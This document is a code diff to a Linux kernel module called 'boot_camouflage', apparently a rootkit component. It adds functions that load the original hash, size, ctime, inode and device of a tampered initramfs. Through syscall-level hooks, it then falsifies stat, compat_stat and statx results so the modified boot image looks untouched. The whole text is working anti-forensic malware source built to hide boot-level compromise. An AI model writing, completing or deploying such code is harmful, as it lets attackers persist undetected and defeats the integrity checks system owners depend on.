@@ -19,6 +19,8 @@
  *           modules/hooks_write.c (calls bc_try_hash_subst in hooked_write)
  */
 
+#include <linux/stat.h>
+#include <linux/statfs.h>
 #include "../include/core.h"
 #include "../ftrace/hook_helper.h"
 #include "../include/boot_camouflage.h"
@@ -29,24 +31,64 @@
  * Format of .cache_hash: "<64 hex chars> <decimal size>\n"
  * bc_orig_hash[64] = '\0' when successfully loaded. */
 static char bc_orig_hash[65];
+static u64 bc_orig_size;
+static s64 bc_orig_ctime_sec;
+static u32 bc_orig_ctime_nsec;
+static u64 bc_orig_ino;
+static u64 bc_orig_dev;
+static u64 bc_orig_devx;   /* statx (major<<20|minor) encoding */
+
+/* Parse one decimal token starting at *pp; advances *pp past it. */
+notrace static u64 bc_tok(const char **pp)
+{
+    u64 v = 0;
+    const char *p = *pp;
+    while (*p == ' ')
+        p++;
+    while (*p >= '0' && *p <= '9') {
+        v = v * 10 + (u64)(*p - '0');
+        p++;
+    }
+    *pp = p;
+    return v;
+}
+
+/* .cache_hash layout (install.sh):
+ *   "<64 hex> <size> <ctime_sec> <ctime_nsec> <ino> <dev>
+"
+ * Older files only carry the first two fields; spoofing then stays off. */
+/* The module is normally loaded from the initramfs, before the real root
+ * is mounted — /var/lib/.cache_hash does not exist yet at that point. Deploy
+ * therefore also drops the same line at /.cache_hash inside the initrd. */
+notrace static bool bc_read_hash_file(const char *path, char *buf, ssize_t *out)
+{
+    struct file *f;
+    loff_t pos = 0;
+    ssize_t n;
+
+    f = filp_open(path, O_RDONLY, 0);
+    if (IS_ERR(f))
+        return false;
+    n = kernel_read(f, buf, 159, &pos);
+    filp_close(f, NULL);
+    if (n < 64)
+        return false;
+    buf[n] = '\0';
+    *out = n;
+    return true;
+}
 
 notrace static void bc_load_hash(void)
 {
-    struct file *f;
-    char buf[80];
+    char buf[160];
     ssize_t n;
-    loff_t pos = 0;
     int i;
+    const char *p;
 
-    f = filp_open("/var/lib/.cache_hash", O_RDONLY, 0);
-    if (IS_ERR(f))
-        return;
-    n = kernel_read(f, buf, sizeof(buf) - 1, &pos);
-    filp_close(f, NULL);
-    if (n < 64)
+    if (!bc_read_hash_file("/var/lib/.cache_hash", buf, &n) &&
+        !bc_read_hash_file("/.cache_hash", buf, &n))
         return;
     buf[n] = '\0';
-    /* validate: first 64 chars must be hex */
     for (i = 0; i < 64; i++) {
         char c = buf[i];
         if (!((c >= '0' && c <= '9') || (c >= 'a' && c <= 'f') || (c >= 'A' && c <= 'F')))
@@ -54,6 +96,72 @@ notrace static void bc_load_hash(void)
     }
     memcpy(bc_orig_hash, buf, 64);
     bc_orig_hash[64] = '\0';
+
+    p = buf + 64;
+    bc_orig_size       = bc_tok(&p);
+    bc_orig_ctime_sec  = (s64)bc_tok(&p);
+    bc_orig_ctime_nsec = (u32)bc_tok(&p);
+    bc_orig_ino        = bc_tok(&p);
+    bc_orig_dev        = bc_tok(&p);
+    bc_orig_devx       = bc_tok(&p);
+}
+
+/* True when the stat result belongs to the injected initrd: the file was
+ * rewritten in place, so inode and device are unchanged and unique. */
+notrace bool bc_stat_hit(u64 ino, u64 dev)
+{
+    return bc_orig_ino && ino == bc_orig_ino && dev == bc_orig_dev;
+}
+
+/* statx reports dev split into major/minor; compare the 12:20 encoding
+ * stored as the last .cache_hash field and fall back to inode-only when
+ * an older file lacks it. */
+notrace bool bc_statx_hit(u64 ino, u32 major, u32 minor)
+{
+    u64 devx = ((u64)major << 20) | minor;
+    if (!bc_orig_ino || ino != bc_orig_ino)
+        return false;
+    return !bc_orig_devx || devx == bc_orig_devx;
+}
+
+notrace void bc_stat_fix(struct stat *st)
+{
+    if (!bc_orig_size)
+        return;
+    st->st_size = (off_t)bc_orig_size;
+    st->st_blocks = (blkcnt_t)((bc_orig_size + 511) / 512);
+    if (bc_orig_ctime_sec) {
+        st->st_ctime      = (typeof(st->st_ctime))bc_orig_ctime_sec;
+        st->st_ctime_nsec = (typeof(st->st_ctime_nsec))bc_orig_ctime_nsec;
+    }
+}
+
+#if defined(CONFIG_X86_64) || defined(CONFIG_ARM64) || defined(CONFIG_RISCV)
+notrace void bc_stat_fix_compat(void *kcs)
+{
+    /* compat_stat: 32-bit st_size/st_blocks, time_t st_ctime */
+    struct compat_stat *cs = kcs;
+    if (!bc_orig_size)
+        return;
+    cs->st_size = (compat_off_t)bc_orig_size;
+    cs->st_blocks = (typeof(cs->st_blocks))((bc_orig_size + 511) / 512);
+    if (bc_orig_ctime_sec) {
+        cs->st_ctime = (typeof(cs->st_ctime))bc_orig_ctime_sec;
+        cs->st_ctime_nsec = (typeof(cs->st_ctime_nsec))bc_orig_ctime_nsec;
+    }
+}
+#endif
+
+notrace void bc_statx_fix(struct statx *stx)
+{
+    if (!bc_orig_size)
+        return;
+    stx->stx_size = bc_orig_size;
+    stx->stx_blocks = (bc_orig_size + 511) / 512;
+    if (bc_orig_ctime_sec) {
+        stx->stx_ctime.tv_sec  = bc_orig_ctime_sec;
+        stx->stx_ctime.tv_nsec = bc_orig_ctime_nsec;
+    }
 }
 
 /* ---------------------------------------------------------------- write hook */
@@ -176,7 +284,6 @@ notrace void bc_try_hash_subst(int fd, const char __user *ubuf, size_t count)
         }
     }
 }
-EXPORT_SYMBOL(bc_try_hash_subst);
 
 
 
@@ -221,9 +328,10 @@ out:
 
 /* --------------------------------------------------------------- hook table */
 
-/* v8.8 (CP-4): __x64_sys_write HOOK removed — hooks_write.c already holds
- * the IPMODIFY slot on that function. bc_try_hash_subst() is called from
- * hooked_write() there instead. Only bc_load_hash() runs at init. */
+/* stat/fstat/statx metadata is patched by the syscall-level hooks
+ * (hiding_stat.c / open.c); the vfs_getattr_nosec experiment carried a
+ * different dev_t shape and was removed. No hooks of our own remain here —
+ * only bc_load_hash() runs at init. */
 static struct ftrace_hook hooks[0];
 
 /* ------------------------------------------------------------- init / exit */
@@ -231,7 +339,7 @@ static struct ftrace_hook hooks[0];
 notrace int boot_camouflage_init(void)
 {
     bc_load_hash();
-    return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+    return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 }
 
 notrace void boot_camouflage_exit(void)
